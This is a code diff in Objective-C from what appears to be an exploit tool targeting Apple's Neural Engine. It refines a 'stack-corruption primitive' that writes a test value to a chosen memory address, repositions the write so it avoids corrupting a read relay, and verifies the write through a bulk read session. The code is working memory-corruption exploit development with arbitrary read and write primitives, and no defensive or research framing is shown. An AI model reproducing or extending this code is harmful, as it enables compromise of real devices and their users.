@@ -5030,35 +5030,21 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             uint64_t *marker = (uint64_t *)((uint8_t *)page + 0x300);
             *marker = originalMarker;
 
-            // ═════ F2-B PROOF-OF-CONCEPT: one write to scratch ═════
-            // Verifies the populateBindIO stack-corruption primitive is live
-            // before spending ANE ops on KBULK.  Costs 1 ANE op.
+            // ═════ F2-B PROOF: write to reversible scratch window ═════
+            // scratch+0x2810 is the 0x40-byte disposable window that won't
+            // corrupt the read relay.  Readback deferred to KBULK (free).
             if (_f2bWriteTemplate) {
-                uint64_t f2bTestAddr = self.scratchAddress;
+                uint64_t f2bTestAddr = self.scratchAddress + 0x2810;
                 uint64_t f2bTestVal  = 0xF2B0DEAD0000CAFE;
                 NSError *f2bErr = nil;
                 BOOL f2bOK = [self write64F2BAtAddress:f2bTestAddr
                                                   value:f2bTestVal
                                                   error:&f2bErr];
                 [self emit:[NSString stringWithFormat:
-                    @"F2B_PROOF target=%@ value=%@ ok=%d err=%@",
+                    @"F2B_PROOF target=%@ value=%@ ok=%d handle_live=%d err=%@",
                     Hex64(f2bTestAddr), Hex64(f2bTestVal),
-                    f2bOK ? 1 : 0,
+                    f2bOK ? 1 : 0, f2bOK ? 1 : 0,
                     f2bErr.localizedDescription ?: @"none"]];
-                if (f2bOK) {
-                    uint64_t readback = 0;
-                    NSError *rbErr = nil;
-                    if ([self read64AtAddress:f2bTestAddr value:&readback
-                                        error:&rbErr] && readback == f2bTestVal) {
-                        [self emit:[NSString stringWithFormat:
-                            @"F2B_VERIFIED readback=%@ MATCH", Hex64(readback)]];
-                    } else {
-                        [self emit:[NSString stringWithFormat:
-                            @"F2B_READBACK readback=%@ expected=%@ err=%@",
-                            Hex64(readback), Hex64(f2bTestVal),
-                            rbErr.localizedDescription ?: @"none"]];
-                    }
-                }
                 [_transport checkpointBatchedJournal];
                 [self flushTranscriptDurably];
             }
@@ -5071,6 +5057,28 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 if ([self beginBulkReadSessionWithError:&bulkErr]) {
                     bulkActive = YES;
                     [self emit:@"KBULK_CARRIER bulk read session active (pre-read)"];
+
+                    // Verify F2-B write via KBULK (costs 0 ANE ops).
+                    if (_f2bWriteTemplate) {
+                        uint64_t f2bAddr = self.scratchAddress + 0x2810;
+                        uint64_t f2bExpected = 0xF2B0DEAD0000CAFE;
+                        uint64_t f2bReadback = 0;
+                        NSError *f2bRbErr = nil;
+                        BOOL f2bRbOK = [self read64AtAddress:f2bAddr
+                                                        value:&f2bReadback
+                                                        error:&f2bRbErr];
+                        if (f2bRbOK && f2bReadback == f2bExpected) {
+                            [self emit:[NSString stringWithFormat:
+                                @"F2B_VERIFIED addr=%@ readback=%@ MATCH",
+                                Hex64(f2bAddr), Hex64(f2bReadback)]];
+                        } else {
+                            [self emit:[NSString stringWithFormat:
+                                @"F2B_READBACK addr=%@ got=%@ expected=%@ ok=%d err=%@",
+                                Hex64(f2bAddr), Hex64(f2bReadback), Hex64(f2bExpected),
+                                f2bRbOK ? 1 : 0,
+                                f2bRbErr.localizedDescription ?: @"none"]];
+                        }
+                    }
                 } else {
                     [self emit:[NSString stringWithFormat:
                         @"KBULK_CARRIER begin failed: %@",
